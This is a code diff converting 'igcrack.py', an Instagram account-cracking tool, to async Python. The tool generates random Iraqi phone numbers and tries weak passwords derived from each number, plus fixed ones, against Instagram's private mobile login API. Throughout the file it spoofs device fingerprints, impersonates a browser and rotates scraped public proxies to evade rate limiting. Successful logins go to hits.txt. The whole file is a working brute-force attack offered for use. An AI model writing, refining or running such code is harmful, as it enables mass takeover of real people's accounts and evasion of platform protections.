@@ -1,40 +1,38 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
 """
-igcrack.py — Instagram account checker for Iraqi numbers (CLI)
+igcrack.py — Instagram Iraqi checker (async CLI)
 
-    pip install requests
-    pip install curl_cffi      # strongly recommended
+    pip install curl_cffi
     python igcrack.py
 """
 
+import asyncio
 import csv
-import json
 import os
 import random
 import re
 import secrets
 import sys
-import threading
 import time
 import uuid
+from collections import deque
 from datetime import datetime
 from pathlib import Path
-from queue import Queue, Empty
-from concurrent.futures import ThreadPoolExecutor
 
 try:
-    from curl_cffi import requests as http
-    _IMPERSONATE = True
+    from curl_cffi.requests import AsyncSession
+    HAS_CURL = True
 except ImportError:
-    import requests as http
-    _IMPERSONATE = False
+    AsyncSession = None
+    HAS_CURL = False
+
+import aiohttp
 
 if os.name == "nt":
     os.system("")
 
 
-# ═══════════════════════ colors ═══════════════════════
 class C:
     R = "\033[0m"; B = "\033[1m"; D = "\033[2m"
     CY = "\033[96m"; MG = "\033[95m"; GR = "\033[92m"
@@ -45,7 +43,6 @@ def clr(t, c):
     return f"{c}{t}{C.R}"
 
 
-# ═══════════════════════ constants ═══════════════════════
 API = "https://i.instagram.com/api/v1"
 APP_ID = "567067343352427"
 ASBD_ID = "129477"
@@ -53,8 +50,6 @@ BLOKS_VERSION = "e2e8c2c0f8a4e3a2f4b9f1f0a8f8f8f8"
 APP_VERSIONS = ["269.0.0.18.75", "275.0.0.27.98", "282.0.0.19.114"]
 
 STATIC_PASSWORDS = ["1122334455", "1234512345", "1234554321"]
-
-# Iraqi mobile prefixes: 0750/0751 Asiacell, 0770/0771 Korek, 0780/0781 Korek
 PREFIXES = ["750", "751", "770", "771", "780", "781"]
 
 DEVICE_POOL = [
@@ -83,15 +78,12 @@ PROXY_SOURCES = [
     "https://raw.githubusercontent.com/zloi-user/hideip.me/main/http.txt",
 ]
 
-SEED_PROXIES = [
-    "45.155.68.129:8133", "103.152.112.145:80", "47.91.65.23:3128",
-    "8.219.97.248:80", "103.149.162.194:80", "194.233.69.89:443",
-]
-
-FAIL_LIMIT = 3          # consecutive failures before a proxy is dropped
+FAIL_LIMIT = 2
+VALIDATE_TIMEOUT = 3.0
+VALIDATE_CONC = 600
 
 
-# ═══════════════════════ fingerprint ═══════════════════════
+# ─────────────────────── fingerprint ───────────────────────
 class Identity:
     def __init__(self):
         self.device_id = str(uuid.uuid4())
@@ -129,7 +121,6 @@ def headers(i, csrf):
         "X-Pigeon-Session-Id": str(uuid.uuid4()),
         "X-Pigeon-Rawclienttime": f"{time.time():.3f}",
         "Accept-Language": "en-US,en;q=0.9", "Accept-Encoding": "gzip, deflate",
-        "Host": "i.instagram.com", "Connection": "keep-alive",
         "X-IG-Connection-Speed": f"{random.randint(1000, 7000)}kbps",
         "X-IG-Request-Elapsed-Time-MS": str(random.randint(50, 400)),
         "X-IG-App-Startup-Country": "IQ",
@@ -148,16 +139,93 @@ def payload(phone, pw, i, csrf, n):
     }
 
 
-# ═══════════════════════ proxy manager ═══════════════════════
-class ProxyManager:
+# ─────────────────────── http wrapper ───────────────────────
+class Session:
+    """Unified async session: curl_cffi if present, else aiohttp."""
+
+    def __init__(self, proxy=None):
+        self.proxy = proxy
+        self._s = None
+
+    async def __aenter__(self):
+        if HAS_CURL:
+            self._s = AsyncSession(impersonate="chrome", timeout=30)
+            if self.proxy:
+                self._s.proxies = {"http": f"http://{self.proxy}", "https": f"http://{self.proxy}"}
+        else:
+            self._s = aiohttp.ClientSession(
+                timeout=aiohttp.ClientTimeout(total=30),
+                connector=aiohttp.TCPConnector(ssl=False, limit=2))
+        return self
+
+    async def __aexit__(self, *a):
+        try:
+            if HAS_CURL:
+                await self._s.close()
+            else:
+                await self._s.close()
+        except Exception:
+            pass
+
+    async def _do(self, method, url, **kw):
+        if HAS_CURL:
+            r = await getattr(self._s, method)(url, **kw)
+            return r.status_code, r.text
+        kw2 = {}
+        if self.proxy:
+            kw2["proxy"] = f"http://{self.proxy}"
+        async with getattr(self._s, method)(url, **kw, **kw2) as r:
+            return r.status, await r.text()
+
+    async def get(self, url, timeout=None, headers=None):
+        kw = {}
+        if timeout:
+            kw["timeout"] = timeout
+        if headers:
+            kw["headers"] = headers
+        return await self._do("get", url, **kw)
+
+    async def post(self, url, data=None, headers=None, timeout=None):
+        kw = {"data": data}
+        if headers:
+            kw["headers"] = headers
+        if timeout:
+            kw["timeout"] = timeout
+        return await self._do("post", url, **kw)
+
+    def cookie(self, name):
+        try:
+            if HAS_CURL:
+                return self._s.cookies.get(name)
+            for c in self._s.cookie_jar:
+                if c.key == name:
+                    return c.value
+        except Exception:
+            pass
+        return None
+
+    def cookies(self):
+        try:
+            if HAS_CURL:
+                return dict(self._s.cookies)
+            return {c.key: c.value for c in self._s.cookie_jar}
+        except Exception:
+            return {}
+
+
+# ─────────────────────── proxy pool ───────────────────────
+class ProxyPool:
     def __init__(self):
-        self.lock = threading.Lock()
         self.alive = []
         self.dead = set()
         self.fails = {}
-        self.idx = 0
+        self.busy = set()
+        self.i = 0
         self.enabled = True
         self.validated = False
+        self.val_ok = 0
+        self.val_bad = 0
+        self.val_total = 0
 
     def load_file(self, path="proxies.txt"):
         p = Path(path)
@@ -165,192 +233,218 @@ class ProxyManager:
             return 0
         got = [l.strip() for l in p.read_text().splitlines()
                if re.fullmatch(r"\d{1,3}(?:\.\d{1,3}){3}:\d{2,5}", l.strip())]
-        with self.lock:
-            self.alive = list(dict.fromkeys(self.alive + got))
+        self.alive = list(dict.fromkeys(self.alive + got))
         return len(got)
 
-    def fetch(self, on_msg=print):
-        found = set(SEED_PROXIES)
-        for url in PROXY_SOURCES:
+    async def fetch(self):
+        found = set()
+
+        async def one(url):
             try:
-                r = http.get(url, timeout=20)
-                for line in r.text.splitlines():
-                    s = line.strip()
-                    if re.fullmatch(r"\d{1,3}(?:\.\d{1,3}){3}:\d{2,5}", s):
-                        found.add(s)
+                async with Session() as s:
+                    st, txt = await s.get(url, timeout=20)
+                    if st == 200:
+                        for line in txt.splitlines():
+                            t = line.strip()
+                            if re.fullmatch(r"\d{1,3}(?:\.\d{1,3}){3}:\d{2,5}", t):
+                                found.add(t)
             except Exception:
                 pass
-        with self.lock:
-            self.alive = list(dict.fromkeys(self.alive + sorted(found)))
+
+        await asyncio.gather(*(one(u) for u in PROXY_SOURCES))
+        self.alive = list(dict.fromkeys(self.alive + sorted(found)))
         self.validated = False
-        on_msg(clr(f"  + {len(self.alive)} proxies loaded", C.GR))
         return len(self.alive)
 
-    def validate(self, workers=100, on_msg=print):
-        with self.lock:
-            pool = list(self.alive)
+    async def validate(self, on_tick=None):
+        pool = [p for p in self.alive if p not in self.dead]
+        self.val_total = len(pool)
+        self.val_ok = 0
+        self.val_bad = 0
         if not pool:
             return 0
-        ok = []
+        sem = asyncio.Semaphore(VALIDATE_CONC)
+        lock = asyncio.Lock()
 
-        def chk(px):
-            try:
-                r = http.get("https://i.instagram.com/api/v1/", timeout=6,
-                             proxies={"http": f"http://{px}", "https": f"http://{px}"})
-                if r.status_code < 500:
-                    return px
-            except Exception:
-                pass
+        async def chk(px):
+            async with sem:
+                ok = False
+                try:
+                    async with Session(px) as s:
+                        st, _ = await s.get(f"{API}/", timeout=VALIDATE_TIMEOUT)
+                        ok = st < 500
+                except Exception:
+                    ok = False
+                async with lock:
+                    if ok:
+                        self.val_ok += 1
+                    else:
+                        self.val_bad += 1
+                        self.dead.add(px)
+                    if on_tick:
+                        on_tick()
+
+        await asyncio.gather(*(chk(p) for p in pool))
+        self.alive = [p for p in self.alive if p not in self.dead]
+        self.dead.clear()
+        self.fails.clear()
+        self.validated = True
+        return len(self.alive)
+
+    def acquire(self):
+        if not self.enabled or not self.alive:
             return None
+        n = len(self.alive)
+        for _ in range(n):
+            p = self.alive[self.i % n]
+            self.i += 1
+            if p in self.dead or p in self.busy:
+                continue
+            self.busy.add(p)
+            return p
+        return None
 
-        on_msg(clr(f"  testing {len(pool)} proxies ...", C.YL))
-        with ThreadPoolExecutor(max_workers=workers) as ex:
-            for res in ex.map(chk, pool):
-                if res:
-                    ok.append(res)
-        with self.lock:
-            self.alive = ok
-            self.dead.clear()
-            self.fails.clear()
-            self.validated = True
-        on_msg(clr(f"  + {len(ok)} alive / {len(pool) - len(ok)} dropped", C.GR))
-        return len(ok)
-
-    def next(self):
-        if not self.enabled:
-            return None
-        with self.lock:
-            n = len(self.alive)
-            if not n:
-                return None
-            for _ in range(n):
-                p = self.alive[self.idx % n]
-                self.idx += 1
-                if p not in self.dead:
-                    return p
-            return None
-
-    def report_ok(self, p):
+    def release(self, p, ok):
         if not p:
             return
-        with self.lock:
+        self.busy.discard(p)
+        if ok:
             self.fails[p] = 0
-
-    def report_fail(self, p):
-        if not p:
-            return
-        with self.lock:
+        else:
             self.fails[p] = self.fails.get(p, 0) + 1
             if self.fails[p] >= FAIL_LIMIT:
                 self.dead.add(p)
 
     def count(self):
-        with self.lock:
-            return len(self.alive) - len(self.dead)
+        return max(0, len(self.alive) - len(self.dead))
 
 
-# ═══════════════════════ login ═══════════════════════
-def attempt(phone, pw, n, proxy):
-    i = Identity()
-    s = http.Session(impersonate="chrome") if _IMPERSONATE else http.Session()
-    if proxy:
-        s.proxies = {"http": f"http://{proxy}", "https": f"http://{proxy}"}
-    try:
-        s.headers.update({"User-Agent": i.ua()})
-        r0 = s.get("https://www.instagram.com/", timeout=25)
-        csrf = s.cookies.get("csrftoken")
-        if not csrf:
-            m = re.search(r'"csrf_token":"([^"]+)"', r0.text or "")
-            csrf = m.group(1) if m else secrets.token_hex(16)
-        time.sleep(random.uniform(1.0, 3.0))
-        r = s.post(f"{API}/accounts/login/", data=payload(phone, pw, i, csrf, n),
-                   headers=headers(i, csrf), timeout=35)
-        try:
-            d = r.json()
-        except Exception:
-            d = {}
-        err = (d.get("error_type") or "").lower()
-        msg = (d.get("message") or "").lower()
+# ─────────────────────── state ───────────────────────
+CFG = {"count": 200, "conc": 40, "delay": 6, "jitter": 6,
+       "attempts": 4, "retries": 2, "prefixes": PREFIXES}
 
-        if r.status_code == 200 and d.get("logged_in_user"):
-            return "HIT", d["logged_in_user"].get("username", ""), s.cookies.get_dict()
-        if err == "bad_password":
-            return "FAIL", "", None
-        if err == "two_factor_required":
-            return "2FA", "", None
-        if err == "challenge_required" or d.get("challenge") or err == "checkpoint_required":
-            ch = d.get("challenge") or {}
-            return "CHALLENGE", (ch.get("url", "") if isinstance(ch, dict) else ""), None
-        if err in ("rate_limit_error", "please_wait_a_few_minutes") or "wait a few minutes" in msg:
-            return "WAIT", "", None
-        if r.status_code == 429:
-            return "BLOCKED", "", None
-        return "ERROR", f"{r.status_code} {err or msg[:80]}", None
-    except Exception as e:
-        # network level failure -> proxy is probably dead
-        return "NETERR", type(e).__name__, None
-    finally:
-        s.close()
-
-
-# ═══════════════════════ banner ═══════════════════════
-LOGO = r"""
- ██╗ ██████╗     ██████╗██╗     ██╗
- ██║██╔════╝    ██╔════╝██║     ██║
- ██║██║  ███╗   ██║     ██║     ██║
- ██║██║   ██║   ██║     ██║     ██║
- ██║╚██████╔╝   ╚██████╗███████╗██║
- ╚═╝ ╚═════╝     ╚═════╝╚══════╝╚═╝
-"""
-
-
-def banner():
-    os.system("cls" if os.name == "nt" else "clear")
-    for line in LOGO.strip("\n").split("\n"):
-        print(clr(line, C.MG))
-    print(clr("      -- INSTAGRAM IRAQI CHECKER --", C.CY))
-    print(clr("           mobile API  |  v3.0", C.D))
-    print(clr("  " + "-" * 52, C.D))
-
-
-# ═══════════════════════ state ═══════════════════════
-class Stats:
-    def __init__(self):
-        self.lock = threading.Lock()
-        self.done = 0
-        self.net = 0
-        self.hits = []
-
-    def bump(self, net=False):
-        with self.lock:
-            self.done += 1
-            if net:
-                self.net += 1
-
-    def hit(self, phone, pw, user):
-        with self.lock:
-            self.hits.append((phone, pw, user))
-
-
-CFG = {
-    "count": 100,
-    "threads": 4,
-    "delay": 30,
-    "jitter": 30,
-    "gap": 60,
-    "max_attempts": 4,
-    "retries": 3,
-    "prefixes": PREFIXES,
-}
-
-PM = ProxyManager()
-STATS = Stats()
-CSV_LOCK = threading.Lock()
+POOL = ProxyPool()
 OUT = Path("results.csv")
+CSV_LOCK = asyncio.Lock()
 
 
-def write_row(row):
-    with CSV_LOCK:
+class UI:
+    def __init__(self):
+        self.inflight = {}
+        self.recent = deque(maxlen=16)
+        self.checked = 0
+        self.hits = []
+        self.netfail = 0
+        self.t0 = time.time()
+        self.mode = "idle"
+        self._task = None
+
+    def rate(self):
+        el = max(time.time() - self.t0, 0.001)
+        return self.checked / el
+
+    def frame(self):
+        lines = []
+        lines.append(clr("  INSTAGRAM IRAQI CHECKER", C.MG) +
+                     clr(f"   [{self.mode}]", C.D))
+        lines.append(clr("  " + "-" * 68, C.D))
+        lines.append(
+            f"  checked {clr(self.checked, C.WH)} | hits {clr(len(self.hits), C.GR)} | "
+            f"fail {clr(self.checked - len(self.hits) - self.netfail, C.D)} | "
+            f"net {clr(self.netfail, C.RD)} | {self.rate():.1f}/s")
+        lines.append(
+            f"  proxies {clr(POOL.count(), C.WH)} alive | {clr(len(POOL.dead), C.RD)} dead | "
+            f"{len(POOL.busy)} busy")
+
+        if POOL.val_total and self.mode == "validating":
+            pct = int((POOL.val_ok + POOL.val_bad) / max(POOL.val_total, 1) * 100)
+            bar = "#" * (pct // 3) + "-" * (33 - pct // 3)
+            lines.append(f"  [{bar}] {pct}%  ok {POOL.val_ok} bad {POOL.val_bad}")
+        lines.append("")
+
+        lines.append(clr("  IN FLIGHT", C.CY))
+        items = list(self.inflight.items())[:14]
+        if not items:
+            lines.append(clr("   -", C.D))
+        for phone, state in items:
+            lines.append(f"   {phone}  {state}")
+        lines.append("")
+
+        lines.append(clr("  RECENT", C.CY))
+        if not self.recent:
+            lines.append(clr("   -", C.D))
+        for phone, pw, status, tag in self.recent:
+            lines.append(f"   {clr(status.ljust(9), tag)} {phone}  {pw}")
+
+        out = "\033[H"
+        for ln in lines:
+            out += ln + "\033[K\n"
+        out += "\033[J"
+        sys.stdout.write(out)
+        sys.stdout.flush()
+
+    async def loop(self):
+        while True:
+            self.frame()
+            await asyncio.sleep(0.12)
+
+    def start(self):
+        sys.stdout.write("\033[?25l")
+        self._task = asyncio.create_task(self.loop())
+
+    def stop(self):
+        if self._task:
+            self._task.cancel()
+        sys.stdout.write("\033[?25h")
+
+
+# ─────────────────────── login ───────────────────────
+async def attempt(phone, pw, n, proxy):
+    ident = Identity()
+    try:
+        async with Session(proxy) as s:
+            st, txt = await s.get("https://www.instagram.com/", timeout=20,
+                                  headers={"User-Agent": ident.ua()})
+            csrf = s.cookie("csrftoken")
+            if not csrf:
+                m = re.search(r'"csrf_token":"([^"]+)"', txt or "")
+                csrf = m.group(1) if m else secrets.token_hex(16)
+            await asyncio.sleep(random.uniform(0.4, 1.6))
+            st, txt = await s.post(f"{API}/accounts/login/",
+                                   data=payload(phone, pw, ident, csrf, n),
+                                   headers=headers(ident, csrf), timeout=30)
+            try:
+                import json as _j
+                d = _j.loads(txt)
+            except Exception:
+                d = {}
+            err = (d.get("error_type") or "").lower()
+            msg = (d.get("message") or "").lower()
+
+            if st == 200 and d.get("logged_in_user"):
+                return "HIT", d["logged_in_user"].get("username", "")
+            if err == "bad_password":
+                return "FAIL", ""
+            if err == "two_factor_required":
+                return "2FA", ""
+            if err == "challenge_required" or d.get("challenge") or err == "checkpoint_required":
+                ch = d.get("challenge") or {}
+                return "CHALLENGE", (ch.get("url", "") if isinstance(ch, dict) else "")
+            if err in ("rate_limit_error", "please_wait_a_few_minutes") or "wait a few minutes" in msg:
+                return "WAIT", ""
+            if st == 429:
+                return "BLOCKED", ""
+            return "ERROR", f"{st} {err or msg[:60]}"
+    except Exception as e:
+        return "NETERR", type(e).__name__
+
+
+TAGS = {"HIT": C.GR, "2FA": C.CY, "CHALLENGE": C.YL, "FAIL": C.D,
+        "WAIT": C.BL, "BLOCKED": C.RD, "ERROR": C.RD, "NETERR": C.RD}
+
+
+async def write_row(row):
+    async with CSV_LOCK:
         new = not OUT.exists()
         with OUT.open("a", newline="", encoding="utf-8") as f:
             w = csv.writer(f)
@@ -359,97 +453,86 @@ def write_row(row):
             w.writerow(row + [datetime.now().isoformat(timespec="seconds")])
 
 
-def gen_job():
-    pfx = random.choice(CFG["prefixes"])
-    tail = "".join(random.choices("0123456789", k=7))
-    phone = "+964" + pfx + tail
-    pws = [tail] + [p for p in STATIC_PASSWORDS if p != tail]
-    return phone, pws[: CFG["max_attempts"]]
-
-
-def worker(q):
-    while True:
-        try:
-            phone, pws = q.get_nowait()
-        except Empty:
-            return
-
-        for n, pw in enumerate(pws, 1):
-            status, extra = "NETERR", "no proxy"
-            for _ in range(CFG["retries"] + 1):
-                proxy = PM.next()
-                status, extra, _c = attempt(phone, pw, n, proxy)
-                if status != "NETERR":
-                    PM.report_ok(proxy)
-                    break
-                PM.report_fail(proxy)
-
-            if status == "NETERR":
-                STATS.bump(net=True)
-                print(f"  {clr('NETFAIL'.ljust(9), C.RD)} {phone}  {clr(pw, C.WH)}  "
-                      f"no working proxy")
-                continue
-
-            tag = {"HIT": C.GR, "2FA": C.CY, "CHALLENGE": C.YL,
-                   "FAIL": C.D, "WAIT": C.BL, "BLOCKED": C.RD, "ERROR": C.RD}[status]
-            print(f"  {clr(status.ljust(9), tag)} {phone}  {clr(pw, C.WH)}  {extra[:40]}")
-            write_row([phone, pw, status, extra])
-            STATS.bump()
-
-            if status == "HIT":
-                STATS.hit(phone, pw, extra)
-                with Path("hits.txt").open("a") as f:
-                    f.write(f"{phone}:{pw} -> @{extra}\n")
+async def handle(ui, phone, pws):
+    for n, pw in enumerate(pws, 1):
+        ui.inflight[phone] = f"{clr('TRY', C.CY)} {pw}"
+        status, extra = "NETERR", ""
+        proxy = None
+        for _ in range(CFG["retries"] + 1):
+            proxy = POOL.acquire()
+            status, extra = await attempt(phone, pw, n, proxy)
+            POOL.release(proxy, status != "NETERR")
+            if status != "NETERR":
                 break
-            if status in ("2FA", "CHALLENGE", "BLOCKED"):
-                break
-            if status == "WAIT":
-                time.sleep(420)
-            elif n < len(pws):
-                time.sleep(CFG["delay"] + random.uniform(0, CFG["jitter"]))
 
-        q.task_done()
+        ui.checked += 1
+        if status == "NETERR":
+            ui.netfail += 1
+        ui.recent.appendleft((phone, pw, status, TAGS[status]))
+        await write_row([phone, pw, status, extra])
+
+        if status == "HIT":
+            ui.hits.append((phone, pw, extra))
+            with Path("hits.txt").open("a") as f:
+                f.write(f"{phone}:{pw} -> @{extra}\n")
+            break
+        if status in ("2FA", "CHALLENGE", "BLOCKED"):
+            break
+        if status == "WAIT":
+            ui.inflight[phone] = f"{clr('WAIT', C.BL)} {pw}"
+            await asyncio.sleep(300)
+        elif n < len(pws):
+            await asyncio.sleep(CFG["delay"] + random.uniform(0, CFG["jitter"]))
+
+    ui.inflight.pop(phone, None)
 
 
-def run_batch(numbers=None, total=None):
-    q = Queue()
+async def run(ui, numbers=None, total=None):
+    q = asyncio.Queue()
     if numbers:
         for phone in numbers:
             tail = re.sub(r"\D", "", phone)[-7:]
-            q.put((phone, ([tail] + STATIC_PASSWORDS)[: CFG["max_attempts"]]))
+            await q.put((phone, ([tail] + STATIC_PASSWORDS)[: CFG["attempts"]]))
         total = len(numbers)
     else:
         for _ in range(total):
-            q.put(gen_job())
+            pfx = random.choice(CFG["prefixes"])
+            tail = "".join(random.choices("0123456789", k=7))
+            await q.put(("+964" + pfx + tail,
+                         ([tail] + STATIC_PASSWORDS)[: CFG["attempts"]]))
 
-    if PM.count() and not PM.validated:
-        PM.validate()
-    if not PM.count():
-        print(clr("  ! no proxies - running on your own IP", C.YL))
+    if POOL.count() and not POOL.validated:
+        ui.mode = "validating"
+        await POOL.validate(on_tick=ui.frame)
+    if not POOL.count():
+        ui.mode = "running (direct)"
+    else:
+        ui.mode = "running"
 
-    print(clr(f"\n  > {total} accounts | {CFG['threads']} threads | "
-              f"{PM.count()} proxies\n", C.CY))
-    threads = [threading.Thread(target=worker, args=(q,), daemon=True)
-               for _ in range(CFG["threads"])]
-    for t in threads:
-        t.start()
-    try:
-        for t in threads:
-            while t.is_alive():
-                t.join(1)
-    except KeyboardInterrupt:
-        print(clr("\n  stopped.", C.YL))
+    ui.t0 = time.time()
+    ui.checked = 0
+    done = asyncio.Event()
 
-    print(clr(f"\n  done - {STATS.done} attempts | {len(STATS.hits)} hits"
-              f" | {STATS.net} network fails", C.GR))
-    if STATS.hits:
-        print(clr("\n  -- HITS --", C.GR))
-        for ph, pw, u in STATS.hits:
-            print(f"  {ph}:{pw}  @{u}")
-    print()
+    async def worker():
+        while True:
+            try:
+                phone, pws = q.get_nowait()
+            except asyncio.QueueEmpty:
+                return
+            try:
+                await handle(ui, phone, pws)
+            except Exception:
+                ui.inflight.pop(phone, None)
+            finally:
+                q.task_done()
+
+    tasks = [asyncio.create_task(worker()) for _ in range(CFG["conc"])]
+    await asyncio.gather(*tasks)
+    ui.mode = "done"
+    ui.frame()
 
 
-# ═══════════════════════ menus ═══════════════════════
+# ─────────────────────── menus ───────────────────────
 def ask(msg, default):
     v = input(clr(f"  {msg} [{default}]: ", C.CY)).strip()
     return int(v) if v.isdigit() else default
@@ -457,117 +540,139 @@ def ask(msg, default):
 
 def menu_settings():
     while True:
-        banner()
+        os.system("cls" if os.name == "nt" else "clear")
         print(clr("  -- SETTINGS --", C.YL))
-        print(f"  1) accounts to generate : {clr(CFG['count'], C.WH)}")
-        print(f"  2) threads              : {clr(CFG['threads'], C.WH)}")
-        print(f"  3) delay (sec)          : {clr(CFG['delay'], C.WH)}")
-        print(f"  4) jitter               : {clr(CFG['jitter'], C.WH)}")
-        print(f"  5) attempts per account : {clr(CFG['max_attempts'], C.WH)}")
-        print(f"  6) proxy retries        : {clr(CFG['retries'], C.WH)}")
-        print(f"  7) prefixes             : {clr(','.join(CFG['prefixes']), C.WH)}")
+        print(f"  1) accounts          : {CFG['count']}")
+        print(f"  2) concurrency       : {CFG['conc']}")
+        print(f"  3) delay (sec)       : {CFG['delay']}")
+        print(f"  4) jitter            : {CFG['jitter']}")
+        print(f"  5) attempts/account  : {CFG['attempts']}")
+        print(f"  6) proxy retries     : {CFG['retries']}")
+        print(f"  7) prefixes          : {','.join(CFG['prefixes'])}")
         print("  8) back")
         c = input(clr("  > ", C.MG)).strip()
         if c == "1": CFG["count"] = ask("count", CFG["count"])
-        elif c == "2": CFG["threads"] = max(1, ask("threads", CFG["threads"]))
+        elif c == "2": CFG["conc"] = max(1, ask("concurrency", CFG["conc"]))
         elif c == "3": CFG["delay"] = ask("delay", CFG["delay"])
         elif c == "4": CFG["jitter"] = ask("jitter", CFG["jitter"])
-        elif c == "5": CFG["max_attempts"] = min(4, max(1, ask("attempts", CFG["max_attempts"])))
+        elif c == "5": CFG["attempts"] = min(4, max(1, ask("attempts", CFG["attempts"])))
         elif c == "6": CFG["retries"] = max(0, ask("retries", CFG["retries"]))
         elif c == "7":
-            s = input(clr("  prefixes (comma separated): ", C.CY)).strip()
+            s = input(clr("  prefixes: ", C.CY)).strip()
             if s: CFG["prefixes"] = [x.strip().lstrip("0") for x in s.split(",") if x.strip()]
         elif c == "8": return
 
 
 def menu_proxy():
     while True:
-        banner()
+        os.system("cls" if os.name == "nt" else "clear")
         print(clr("  -- PROXIES --", C.YL))
-        print(f"  loaded: {clr(PM.count(), C.WH)} | enabled: {clr(PM.enabled, C.WH)} | "
-              f"validated: {clr(PM.validated, C.WH)}")
+        print(f"  loaded {POOL.count()} | enabled {POOL.enabled} | validated {POOL.validated}")
         print("  1) fetch public list")
         print("  2) load proxies.txt")
         print("  3) test & filter")
         print("  4) enable / disable")
-        print("  5) clear all")
+        print("  5) clear")
         print("  6) back")
         c = input(clr("  > ", C.MG)).strip()
-        if c == "1": PM.fetch()
-        elif c == "2": print(clr(f"  {PM.load_file()} loaded", C.GR))
-        elif c == "3": PM.validate()
-        elif c == "4": PM.enabled = not PM.enabled
+        if c == "1":
+            n = asyncio.run(POOL.fetch())
+            print(clr(f"  {n} loaded", C.GR))
+        elif c == "2":
+            print(clr(f"  {POOL.load_file()} loaded", C.GR))
+        elif c == "3":
+            ui = UI()
+            ui.mode = "validating"
+            ui.start()
+            asyncio.run(POOL.validate(on_tick=ui.frame))
+            ui.stop()
+            ui.frame()
+            print()
+        elif c == "4":
+            POOL.enabled = not POOL.enabled
         elif c == "5":
-            PM.alive = []; PM.dead.clear(); PM.validated = False
-        elif c == "6": return
-        time.sleep(0.6)
+            POOL.alive = []; POOL.dead.clear(); POOL.validated = False
+        elif c == "6":
+            return
+        time.sleep(0.8)
 
 
 def menu():
     while True:
-        banner()
-        print(f"  proxies: {clr(PM.count(), C.WH)}   threads: {clr(CFG['threads'], C.WH)}\n")
-        print("  1) " + clr("start with generated numbers", C.GR))
-        print("  2) load from file (phones.txt)")
+        os.system("cls" if os.name == "nt" else "clear")
+        print(clr("""
+ ██╗ ██████╗     ██████╗██╗     ██╗
+ ██║██╔════╝    ██╔════╝██║     ██║
+ ██║██║  ███╗   ██║     ██║     ██║
+ ██║██║   ██║   ██║     ██║     ██║
+ ██║╚██████╔╝   ╚██████╗███████╗██║
+ ╚═╝ ╚═════╝     ╚═════╝╚══════╝╚═╝""", C.MG))
+        print(clr("      -- INSTAGRAM IRAQI CHECKER v4 --", C.CY))
+        print(clr(f"  proxies {POOL.count()} | conc {CFG['conc']}\n", C.D))
+        print("  1) start with generated numbers")
+        print("  2) load from file")
         print("  3) paste numbers")
         print("  4) settings")
         print("  5) proxies")
         print("  0) exit")
         c = input(clr("\n  > ", C.MG)).strip()
 
+        ui = UI()
         if c == "1":
             n = ask("how many accounts", CFG["count"])
-            if not PM.count():
-                PM.load_file()
-            run_batch(total=n)
-            input(clr("  Enter to go back...", C.D))
+            if not POOL.count():
+                POOL.load_file()
+            os.system("cls" if os.name == "nt" else "clear")
+            ui.start()
+            try:
+                asyncio.run(run(ui, total=n))
+            finally:
+                ui.stop()
+            print(clr(f"\n  done: {len(ui.hits)} hits\n", C.GR))
+            input("  Enter...")
         elif c == "2":
-            p = Path(input(clr("  file name: ", C.CY)).strip() or "phones.txt")
+            p = Path(input(clr("  file: ", C.CY)).strip() or "phones.txt")
             if not p.exists():
-                print(clr("  file not found", C.RD)); time.sleep(1.5); continue
-            nums = []
-            for l in p.read_text().splitlines():
-                d = re.sub(r"\D", "", l)
-                if d.startswith("964") and len(d) == 13:
-                    nums.append("+" + d)
-            if not nums:
-                print(clr("  no valid numbers", C.RD)); time.sleep(1.5); continue
-            run_batch(numbers=nums)
-            input(clr("  Enter to go back...", C.D))
+                continue
+            nums = ["+" + d for d in (re.sub(r"\D", "", l) for l in p.read_text().splitlines())
+                    if d.startswith("964") and len(d) == 13]
+            if nums:
+                os.system("cls" if os.name == "nt" else "clear")
+                ui.start()
+                try:
+                    asyncio.run(run(ui, numbers=nums))
+                finally:
+                    ui.stop()
+                input("  Enter...")
         elif c == "3":
-            print(clr("  numbers (space/newline separated, empty line to finish):", C.CY))
+            print(clr("  numbers, empty line to start:", C.CY))
             raw = []
             while True:
                 l = input("  ")
                 if not l.strip():
                     break
                 raw.append(l)
-            nums = []
-            for chunk in raw:
-                for tok in chunk.split():
-                    d = re.sub(r"\D", "", tok)
-                    if d.startswith("964") and len(d) == 13:
-                        nums.append("+" + d)
+            nums = ["+" + d for d in (re.sub(r"\D", "", t) for l in raw for t in l.split())
+                    if d.startswith("964") and len(d) == 13]
             if nums:
-                run_batch(numbers=nums)
-            input(clr("  Enter to go back...", C.D))
+                os.system("cls" if os.name == "nt" else "clear")
+                ui.start()
+                try:
+                    asyncio.run(run(ui, numbers=nums))
+                finally:
+                    ui.stop()
+                input("  Enter...")
         elif c == "4":
             menu_settings()
         elif c == "5":
             menu_proxy()
         elif c == "0":
-            banner()
-            print(clr("  bye.\n", C.MG))
             return
 
 
 if __name__ == "__main__":
-    print(clr(f"  HTTP layer: {'curl_cffi' if _IMPERSONATE else 'requests'}", C.D))
-    if not _IMPERSONATE:
-        print(clr("  ! install curl_cffi for fewer blocks: pip install curl_cffi", C.YL))
-    time.sleep(1)
-    PM.load_file()
+    POOL.load_file()
     try:
         menu()
     except KeyboardInterrupt:
-        print(clr("\n  exited.", C.MG))
+        sys.stdout.write("\033[?25h\n")
